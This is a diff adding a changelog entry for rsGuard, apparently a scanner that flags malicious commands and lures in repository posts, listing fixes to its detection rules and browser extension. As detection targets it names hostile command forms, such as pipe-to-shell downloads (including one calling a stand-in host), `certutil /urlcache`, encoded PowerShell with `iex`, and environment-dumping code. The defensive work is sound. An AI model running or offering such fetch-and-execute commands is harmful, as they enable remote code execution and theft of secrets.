@@ -1,5 +1,40 @@
 # Changelog
 
+## 2.6.1
+
+The rules, the browser extension and the Action were read line by line. What follows are mistakes in them, there are no new rules. Some comments are hidden now that 2.6.0 leaves visible,
+since most of these gaps were in the rules for dangerous commands.
+
+- An address without `https://` is also read with a port (`203.0.113.5:8080/a`), as IPv6, as one long number and in letters other than Latin.
+  2.6.0 saw no address there, so such a command got no label at all.
+- A shell is found behind `|&`, `exec`, `nohup`, variables in front, several options of `sudo`, any folder and up to three filters such as `cat` or `gzip -d`, and in `<<<` and `>(...)`.
+- PowerShell: short and unusual forms of `-EncodedCommand`, quotes and dashes from a word processor, `iex` found by a pattern such as `gcm i*e-ex*`, `InvokeScript`, `AddScript` and `GetStringAsync`.
+  Variables such as `$env:u` are followed now, which also ends false alarms about projects that name their own installer that way.
+- `curl ... | cmd`, `for /f ... in ('curl ...') do`, `certutil /urlcache`, `base64 -id` and `printf '\x63...' | sh` are found.
+- A second address behind joined options, as in `curl https://get.docker.com -bo other.example/a | sh`, is no longer covered by the trusted first one, and neither is `DOWNLOAD_URL=other.example`. And
+  `curl -fsSLo install.sh` with a trusted address gets no label any more.
+- Reading an answer on your own computer, such as `curl ... | python3 -m json.tool` or `| python3 -c "import json..."`, no longer counts as running it. With a claim that something
+  worked, from an account less than a week old, an honest comment could be hidden for that.
+- Long harmless text in front of a command no longer uses up what rsGuard decodes, neither Base64 nor variables.
+- A command split by `**`, `\` or by invisible signs written as `&zwnj;` or `&#8203;` is read as the page shows it.
+- `archive-password`, `patched-build`, `fix-archive`, `odd-archive` and `support-chat` look at every place where a link stands, whatever its capitals and letters. They used to look at the
+  first link to a site only. A password also counts as "password for the archive is x" and "password → x".
+- `clone-and-run` looks at every repository that a post names, `repeated-text` works in Chinese, Japanese and Thai, and `secret-reader` knows copies of the whole environment such as `{**os.environ}`.
+- `install-code` finds a hook that stands on one line with others or on two lines, `hidden-code` also reads compiled languages and `action.yml`, and `weaker-workflow` notices when
+  `persist-credentials: false` is taken out. C# files such as ``Hub`T.cs`` get no label.
+- A long post with a single letter of another alphabet, such as Greek or Thai, took up to ten times as long as others, in the browser too. It no longer does.
+- A hidden note of CodeRabbit that names its own installer gets no label. The installer is on the list now, and known installers count in HTML comments as well.
+- `agent-config` and `agent-text` know more places that assistants read: `.vscode/mcp.json`, `.agents/`, `.windsurf/`, `.clinerules` and the folders `hooks`, `instructions`,
+  `prompts`, `agents` and `skills` in `.github/`.
+- An address with brackets in it, such as `fix(1).zip`, is read to its end.
+- `edited-in` compares with what readers saw before. A command that first stood in an HTML comment counted as nothing new when an edit made it visible.
+- `repeated-text` counts an issue and the comments below it as one thread. The same words in two issues and a comment below each used to look like four.
+
+Browser extension:
+
+- Text of a blocked post can no longer be dragged out of the page. A terminal takes that like a paste.
+- A `<br>` in code and a line or caption between two texts keep them apart. Two commands could run into one word there, and no rule saw them.
+
 ## 2.6.0
 
 - `coin-recovery` also finds the ad in the 16 other languages that rsGuard knows. Of 38 real English ads that a program translated into each of them it found 84%.
